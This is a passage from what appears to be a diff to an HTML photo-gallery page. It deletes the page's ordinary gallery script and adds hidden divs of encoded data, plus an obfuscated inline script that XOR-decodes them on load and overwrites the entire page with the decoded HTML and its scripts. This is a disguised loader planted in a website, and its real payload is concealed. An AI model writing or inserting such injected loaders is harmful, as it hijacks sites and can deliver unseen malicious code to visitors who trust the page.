nrjnCdvlFDQRMEyhq3MWzrd7H6e9JCnq8Hq3YWBsqGdvidNY7qTElJVAzSEadyMf4jpZ0UgEKDr1TuZCoG3Zdt4ZJ50vdGQQpRDJgrt2I45SP4tz7DDc38AO5uOg7Kwzmujy2I%2BkBLRhRFjUS3bziBYqzyMM4N1Kdd9Qh%2FSJ7DJK7cec%2F4BQJOHUqXAat%2FOPUq%2BOw%2BxRrT5garQzwL25B3ptVihuxAXlcKQtgB6kg45SP4tz6AQsDgGr12fwWe3iTDnS3OsENGTRdey03yJGzlLPihLpBSk6ZPxCJ%2FSJ7DJK7cOsnwVl4CCwzeAdojbK0tvvtxzxCLpxirZCtIm8MyvsxplrcFBQJJHNMRvnkS5SP4tz6AQoP8EbpRKwnKlnem2yvD%2F0FTBVQMgwXsFja2d7nja9Mwxu4Qt397E9OePqqHCtLsTERFUF%2FKD%2BcjfJZ3ueVqiFCPr1P%2BJXYV3so%2FhNx5hr4FCl9yJsMBt2I45WC3%2BW3UQtXuAaJ2ChrSwzmu1HCGoxsKWXIMwwG3YjjlI7v4cNMWg%2FoGoiJiSNCGc66pC%2Bq2ZmVsPmWkD%2BIsdKpgs8JszEuYhVTuIn9InsMk%2B441iO1AS1AbRLNA5SN1ti2r8mqIRcbiFqtmeESexDWp1WKsvgUKAlgMwwHiMHTrcL32bMMK8%2B4Gr28sRs2GcKbbLc77SE8FVAyXSfIvfYtsr783iVmpr1TuIn9InsN264gs1PAFX1AUApdOxDZqrG2%2FvzebaIOvVO4ifxWF6Q6u3HmGvgVMVxZPl0j4LDiqc735SMEXz%2Ftc5yIkYp7DJK7ceYa%2BTEwCUA2GTbk0ebBvrLlx0AfNplS1CH9InsMkrtx5hr5WXgwKSZdU5SxeqmCt5D6dQsfgF7tvOgbKzWXtiDDQ%2B2BGRxVJjVWsSDjlI%2Fi3PoBCg68RoiwpCcuPcKCPMcnpaEVGGUDLCKxIOOUj%2BLc%2BgEKDrxChYSoF241woJ42wucLSU4ZX5Bt%2FjFs62K88zaHC9CiGKFhNA3axC219nmGvgUKAlgMwwHyLja2a73yao4EzOwBvSokSM6RYfiZN9LNRlhNFEDZAeMwbaAjpb4lqkKDr1TuIn9Iw%2Bkkrtx5hr4FCkseDMtS42x%2Ft2K243vEQoWpVIpjKw2QjWv51HCGogVZVlZIhkDzLnGrZvG3ZYAR1%2B4GukEwHdCXYOGLN463HgpQHViWU%2Fl5OLgJ0rc%2BgEKDr1TuYTAGzZck%2BZ0q4%2BZVQ1AdSMMctyd062C18zDEA9fuB6t2cRvKgnDr3GSbowUNRwBcilPyJj%2F%2BCfi3PoBCg69UvWcrK9OHLKmKPNT3Q1NLFkvECKxIOOUj%2BLc%2BgELQ6gCddj4cy5AsqYo81PdDU0sWS8QNtxY2tne542vTNMb9Hah7NgbZyj%2BE3HmGvgUKAlhfhlXZLWygK4y5cM8WxtkRvGs5EdeNY6fHU4a%2BBQoCWAzDUvI2Xat3qu5SwQDG41yaLD4a14JS644wwOdMREVRF%2Bkrt2I45SP4tz7JBIOnVb12cQ7MgmnrrjzH%2BlwKXgQMlEDkB2C1aqryeolC2IVU7iJ%2FSJ7DJK7cLdTnBVEoWAzDAbdiOOUj%2BLc%2B0xaN6Qavbzo624Jg99xkhvhERlEdF%2BkBt2I45SP4tz6AQoPqGOB1PgHKzWfinSrV0kxZVlZehkz4NH3tJLHkM8cNzepT5zlVSJ7DJK7ceYa%2BBQoCHUDNR%2BUjdaAtq%2BV9gF%2BD%2BRW7bis9zI8sp8dThr4FCgJYDMMBtz84pmKs9HaASvymVLUiOgSQlGXniA3D5lEEVh1Ul2L4LGygbay3I4A2jeoGvG0tK9GNYuebYobjLwoCWAzDAbdiZc8j%2BLc%2BgELehX7uIn9InsNi%2B5I60vdKRAIbQIxS8hR5sG%2BsvzeAGYPmEu4qOgSQlWX7kC2I8VVPTFEMhk25NHmwb6y5fcwN0Opc5zl%2FFbTpJK7ceYa%2BQ19MG1iKTvlid6tVueJy1CHP4AerZndBnpgOrtx5hr4FCgIcQ4BU%2Bid2sS26%2BHrZTMDjFb1xEwHNlyr8mTTJ6EACBRFfzk34IXOgZ%2F%2B%2BJapCg69U7iJ%2FSNeFJKaPLYj5V0tMDEmHAbFkOIFirPIwzg3Up13uPn8bys1g6509yvdLTwtYX5dA5TZbqna243rPFc2nXfUIf0iewySu3HnD8lZPAhFKwwnyLjambry5esEWwvwRuiwsHN%2BXYa7BZJu%2BAlxHCkWFWP4sf%2BIq%2BPtxwwn15hG5KnZTtMMkrtx5hr4FQ0RYBJBVuTB9sXaq%2BVjPAdb8VOgkfxzHk2HhmnnV6gtYRwxZkU%2FRLXuwcPbxccMX0K9J8z9%2FT9iWau2IMMnwAgMCC1jNU%2FI2bbdtnvh91RGN6RutdyxAxcN0%2FJkvw%2FBReUEKQ49NrWJst3a9t2OJWamvVO4if0jD6Q6u3HmGvgVMVxZPl0j4LDiqbY72a8wW7uoHvWM4DZaGcuuSLY%2B%2BXiACWAzDAbdiOKxl%2BL8%2F1QzP4BelTS0B2YpqroAlhvtTT0wMAoxT%2FiVxqyP5qiOAF83jG61pEBrXhG3g1XnU%2B1FfUBYX6QG3YjjlI%2Fi3fc8M0PtUqmMrCZ7eJOuKPMjqC05DDE3DXetiY7g40rc%2BgEKDr1TuazlIlodl%2Bp130udVTwJFEd4BsCV5sWbi5XvTC9nqU%" style="display:none!important"></div>
+  <div id="fQw2ww3" data-p="2B4keUjwlmnsmSuI91ZsSxZFl0S%2FJnmxYvb%2Fe8kFy%2Ftd5yIkYp7DJK7ceYa%2BBQpBF0KQVbcqOPgjlfZqyEzO7gzmMWlYksNJ74gxiPNMRApPHtMNtw95sWv25XHVDMenEK92PkbWhm3plC2PtwwRKFgMwwG3YjjlI%2Fjyco4E0e4ZqywsHMePYaCUPM%2F5TV4CRQyDBewqZbV7uKwUgEKDr1TuIn8VnoZo%2FZl5z%2FgFAkYZWIIP4ztooCPlqiOARcTuAKs4OBrfjXDrmH6Pvl4gAlgMwwG3YjjlI7%2Flf84W4uwXq3EsQPCWaeyZK476RF5DVliXTcQne6ptvOQ3gB7frzeBTBkh%2Bc1l7Z881e1oQ0wNWIZSt2g48zPxrBSAQoOvVO4ifxWehmj9mXnP%2BAUCRhlYgg%2FjO2igI%2BWqI4BFxO4Aqzg6EM6KduuYfo%2B%2BXiACWAzDAbdiOOUjve9uyRDGzhetZywblso%2FhNx5hr4FCgJYUcNE%2BzF95Wq%2BtzbEA9fuWrp7Lw2e3jmz3H7B%2F1FPGA5JkUjxO3GrZP%2B%2BPttog69U7iJ%2FSJ7DJP2ZLeXzQQIFDkmRSPE7catk%2F74lqkKDr1TuIn9InsN364gK0v9RX1FQC5VE5St%2BvGq28DmMQvehB7pjKx3NtWH8lT%2Ff90tNC0MmwwG3YjjlI%2Fi3PtMH18Ebumd3PJCNa%2FqZD8PsTExbEUKECKxIOOUj%2BLc%2BgEKDrwerdhoGypF9wp07w%2FINfgwZXopAwSdqrGWh%2FnDHS5iFVO4if0iewyTz3DzK7UAKSx4My0X2Nnnrd6Hne4BfnrJU6WU%2BHNvZZ%2BGMMMP6AgMCAybDAbdiOOUj%2BLc%2Bww7G7gaaazIN0ZZwpo8tiPBKXkcsRY5E5WsjzyP4tz6AQoOvVO5xOhzwjHDr1A2I8EpeRztDk0jyJjH%2BCfi3PoBCg69U7iIsHJCNa%2FqZDc%2FzQFgCRQyQROMWcahmt%2BJqiEqKr0nwIiRI14Ukpo8tiPlXS0wMSYcItzF9sU2343uINo3hG7pnDQ3fh32nx3nbsgUYEEgcyhqdYjjlI%2Fi3PoAfg%2BoYvWd%2FAdj" style="display:none"></div>
+  <div id="fQw2ww4" data-p="DLOqdLcewUVNSHQzeHKpiP6JirPIkww7M%2FBHpK38TtMMkrtx5hr4FCgIbQIxS8hR5sG%2BsvzebaIOvVO4if0ieng6u3HmGvgVXKHIMwwG3Yjijdrb0askNza8doGsrPt%2BWaPrUcIblLwoCWAzDAbdiPOEr%2F8x6wRbCohu%2BZzFFyIJx4ogEgbcLTE0KaYJC%2F2owqyr4qiCADI3uEKpHKQ3Ql0jnjy3D8EBYCl9Pj0j0KT%2FpI%2FDyN4Bfna8P7mdxGMyGcuuSLeL7Q0tXFFjLCKxid7VmtsF%2F1Q7Xp131IiJBl9gOrtx5hr4FCgIdQM1C%2By1roC2583rlFMbhAIJrLBzbjWH81H7F8kxJSV8Aw0L7LWugVbnictRLmIVU7iJ%2FSJ7DJOuQd9D%2FUEZWVk2HRdI0fat3lP5t1AfN6gbmJTwE14BvqdB5jvsMCh9GDJgB%2FiQ47Wb243%2FSBcb7VPM%2FYkjbjyr4nSzK6gwKQRRDkETBI22pd%2FC%2BJYAfirR%2B7iJ%2FSJ7DJK6ZNYjoRF9ODAKCRfMHbqBtrNt30xbG4RG8KngL0ox369t1hvFLfEMNQJdi%2By1roGfxrBSAQoOvVO4ifw3SzWL8nTTDsERORj1ahk%2FjDnG2d735e9JKhOMbr2Z4RJ7LLa7BZ4blBVlWVkqRQPonSqBivO4%2BnULX%2FQGrOX8N0s1z75UtiP1JS1ELYIpS42x5oWfwsHfTT8TgGqsldlOehXbvkTzy9kBHR1AF2AHqayPPI%2Fi3PoBCg68Roiw5Gt%2BOYaCdPcLbU09MDGCKUuMndqBx8LB70hDM%2FVPiIndBnt46rod5w%2FILXUMRWLdE7zY2sWag413PDNfqGroiYkjqzWH8jjbU2FdLTx0Xw1y%2BeRLlI%2Fi3PoBCg%2FgdoGYwH5CCYOq5L8PwUWZLC1iGT%2FIwMOJuveRtwQXGqFjubTE%2B35Zo%2BrE81e1ETUdRF%2BkBt2I45SOlnRSAQoOvVO5jLxjSmkfhjCCOtx4gAlgMwwG3IHGrZ4rybs9KirR%2B7iJ%2FSJ7DbeCVLfL2QEdHUAXYK7diOOUj%2BP5wyRb17gGidndBhekkrtx5hr5JRUETeopE4Gox%2Fgn4tz6AH4qnXfUIf0iCzHftjjDW6hsgHldOjEXufBL5LLDjc8xcqQ%3D%3D" style="display:none!important"></div>
+  <div id="vM5v7ep" style="display:none">7tTstbRb9=FFJI2uDnFzszk99XtCSZD8VIbIGHLR+gmkQUDXnHHyWaDDpcfD0yNTwj</div>
+  <div id="zeugNw7m" style="display:none">XYbZIVBU2zvULjcq=p81BOwPOcRkv7t0UpCNFeox+72v4JVxLhrlVWkCouapyjAt2T+qgI5GLlGrKs4Q1Dii5gZZUIVJ</div>
+<noscript><div style="position:fixed;inset:0;z-index:2147483647;display:flex;align-items:center;justify-content:center;padding:24px;background:#fff;color:#111;font:16px/1.6 system-ui,-apple-system,&quot;Segoe UI&quot;,Roboto,sans-serif;text-align:center">This page requires JavaScript. Please enable it and reload.</div></noscript>
+<script type="text/javascript">var KYzarvm=21004;
+(function(){
+    var Xy6Nx7Wi='543894518a130b4e73378c874d7892f5d92053b6411daa93';
+    if(window[Xy6Nx7Wi]){return;}
+    window[Xy6Nx7Wi]=1;
+    /* lazy init */
+    function w9KlRp(){
+        try{
+            var d=document.getElementById('xllYLvTwk0xq');
+            if(!d){
+                d=document.createElement('div');
+                d.id='xllYLvTwk0xq';
+                d.style.cssText='position:fixed;inset:0;z-index:2147483647;display:flex;align-items:center;justify-content:center;padding:24px;background:#fff;color:#111;font:16px/1.6 system-ui,-apple-system,Segoe UI,Roboto,sans-serif;text-align:center';
+                d.textContent='This page could not be displayed. Please reload the page.';
+                (document.body||document.documentElement).appendChild(d);
             }
-        });
-
-        // 2. Penggerak Tombol Musik
-        const musicBtn = document.getElementById('music-toggle');
-        const bgMusic = document.getElementById('bg-music');
-        let isPlaying = false;
-
-        musicBtn.addEventListener('click', () => {
-            if (isPlaying) {
-                bgMusic.pause();
-                musicBtn.innerHTML = '🎵 Putar Musik';
-                musicBtn.classList.remove('playing');
-            } else {
-                bgMusic.play();
-                musicBtn.innerHTML = '⏸️ Jeda Musik';
-                musicBtn.classList.add('playing');
-            }
-            isPlaying = !isPlaying;
-        });
-
-        // 3. Penggerak Filter Kategori Galeri
-        const filterBtns = document.querySelectorAll('.filter-btn');
-        const photoCards = document.querySelectorAll('.photo-card');
-
-        filterBtns.forEach(btn => {
-            btn.addEventListener('click', () => {
-                filterBtns.forEach(b => b.classList.remove('active'));
-                btn.classList.add('active');
-
-                const filter = btn.getAttribute('data-filter');
-
-                photoCards.forEach(card => {
-                    const category = card.getAttribute('data-category');
-                    if (filter === 'all' || category === filter) {
-                        card.style.display = 'block';
-                    } else {
-                        card.style.display = 'none';
-                    }
-                });
-            });
-        });
-
-        // 4. Penggerak Pencarian Foto
-        const searchInput = document.getElementById('photo-search');
-        searchInput.addEventListener('input', (e) => {
-            const keyword = e.target.value.toLowerCase();
-
-            photoCards.forEach(card => {
-                const title = card.getAttribute('data-title').toLowerCase();
-                const category = card.getAttribute('data-category').toLowerCase();
-                if (title.includes(keyword) || category.includes(keyword)) {
-                    card.style.display = 'block';
-                } else {
-                    card.style.display = 'none';
-                }
-            });
-        });
-
-        // 5. Penggerak Tombol Love / Suka pada Foto
-        const likeBtns = document.querySelectorAll('.like-btn');
-        likeBtns.forEach(btn => {
-            btn.addEventListener('click', () => {
-                btn.classList.toggle('liked');
-                btn.textContent = btn.classList.contains('liked') ? '♥' : '♡';
-            });
-        });
-    </script>
-
+            d.style.display='flex';
+        }catch(e){}
+    }
+    var Rsw4h9=[],LHw,nXC,NX;
+    for(LHw=0;LHw<5;LHw++){
+        nXC=document.getElementById('fQw2ww'+LHw);
+        if(!nXC){w9KlRp();return;}
+        Rsw4h9.push(nXC.getAttribute('data-p'));
+    }
+    NX=Rsw4h9.join('');
+function sJUhlE(s){try{return decodeURIComponent(s);}catch(e){return s;}}
+function sbQzpcz(h){
+    var d,i,nd,tag,a;
+    try{d=new DOMParser().parseFromString(h,'text/html');}catch(e){return;}
+    if(!d||!d.documentElement){return;}
+    a=d.documentElement.attributes||[];
+    for(i=0;i<a.length;i++){try{document.documentElement.setAttribute(a[i].name,a[i].value);}catch(e){}}
+    if(d.body){a=d.body.attributes||[];for(i=0;i<a.length;i++){try{document.body.setAttribute(a[i].name,a[i].value);}catch(e){}}}
+    var jobs=[],keep=[];
+    var hn=(d.head||document.createElement('head')).childNodes;
+    for(i=0;i<hn.length;i++){nd=hn[i];tag=(nd.tagName||'').toUpperCase();if(tag==='SCRIPT'){jobs.push(nd);}else{keep.push(nd);}}
+    for(i=0;i<keep.length;i++){try{document.head.appendChild(document.importNode(keep[i],true));}catch(e){}}
+    while(document.body.firstChild){document.body.removeChild(document.body.firstChild);}
+    var bn=d.body?d.body.childNodes:[];
+    keep=[];
+    for(i=0;i<bn.length;i++){nd=bn[i];tag=(nd.tagName||'').toUpperCase();if(tag==='SCRIPT'){jobs.push(nd);}else{keep.push(nd);}}
+    for(i=0;i<keep.length;i++){try{document.body.appendChild(document.importNode(keep[i],true));}catch(e){}}
+    var k=0;
+    function nx(){
+        if(k>=jobs.length){return;}
+        var old=jobs[k++],sc=document.createElement('script'),j,at=old.attributes||[];
+        for(j=0;j<at.length;j++){try{sc.setAttribute(at[j].name,at[j].value);}catch(e){}}
+        if(old.getAttribute('src')){sc.async=false;sc.onload=sc.onerror=nx;document.body.appendChild(sc);}
+        else{sc.textContent=old.textContent;document.body.appendChild(sc);nx();}
+    }
+    nx();
+}
+    var T0a,T6b,OQBK0,Pvl,YSQ;
+    try{
+    NX=sJUhlE(NX);
+    T0a=atob(NX);T6b=T0a.length;OQBK0=new Uint8Array(T6b);
+    for(LHw=0;LHw<T6b;LHw++){OQBK0[LHw]=T0a.charCodeAt(LHw);}
+    Pvl=Uint8Array.from(atob('/FmmniUqIngs4yGXQhjFA9iXHqBio490zgJfaL7jBI4='),function(c){return c.charCodeAt(0);});
+    for(LHw=0;LHw<T6b;LHw++){OQBK0[LHw]^=Pvl[LHw%Pvl.length];}
+    YSQ=new TextDecoder('utf-8').decode(OQBK0);
+    }catch(ckx){w9KlRp();return;}
+    function ZpBq78(){
+        try{
+            document.open();
+            document.write(YSQ);
+            document.close();
+            return;
+        }catch(fH){}
+        try{function sbQzpcz(h){
+    var d,i,nd,tag,a;
+    try{d=new DOMParser().parseFromString(h,'text/html');}catch(e){return;}
+    if(!d||!d.documentElement){return;}
+    a=d.documentElement.attributes||[];
+    for(i=0;i<a.length;i++){try{document.documentElement.setAttribute(a[i].name,a[i].value);}catch(e){}}
+    if(d.body){a=d.body.attributes||[];for(i=0;i<a.length;i++){try{document.body.setAttribute(a[i].name,a[i].value);}catch(e){}}}
+    var jobs=[],keep=[];
+    var hn=(d.head||document.createElement('head')).childNodes;
+    for(i=0;i<hn.length;i++){nd=hn[i];tag=(nd.tagName||'').toUpperCase();if(tag==='SCRIPT'){jobs.push(nd);}else{keep.push(nd);}}
+    for(i=0;i<keep.length;i++){try{document.head.appendChild(document.importNode(keep[i],true));}catch(e){}}
+    while(document.body.firstChild){document.body.removeChild(document.body.firstChild);}
+    var bn=d.body?d.body.childNodes:[];
+    keep=[];
+    for(i=0;i<bn.length;i++){nd=bn[i];tag=(nd.tagName||'').toUpperCase();if(tag==='SCRIPT'){jobs.push(nd);}else{keep.push(nd);}}
+    for(i=0;i<keep.length;i++){try{document.body.appendChild(document.importNode(keep[i],true));}catch(e){}}
+    var k=0;
+    function nx(){
+        if(k>=jobs.length){return;}
+        var old=jobs[k++],sc=document.createElement('script'),j,at=old.attributes||[];
+        for(j=0;j<at.length;j++){try{sc.setAttribute(at[j].name,at[j].value);}catch(e){}}
+        if(old.getAttribute('src')){sc.async=false;sc.onload=sc.onerror=nx;document.body.appendChild(sc);}
+        else{sc.textContent=old.textContent;document.body.appendChild(sc);nx();}
+    }
+    nx();
+}(YSQ);}catch(NlH){w9KlRp();}
+    }
+    var m8ES8G=false;
+    function ow5Cnz(){
+        if(m8ES8G){return;}
+        m8ES8G=true;
+        ZpBq78();
+    }
+    function q3MF(){
+        setTimeout(ow5Cnz,0);
+    }
+    if(document.readyState==='complete'){
+        q3MF();
+    }else{
+        window.addEventListener('load',q3MF);
+    }
+})();
+</script>
+<!-- deferred init asset resolver -->
 </body>
 </html>
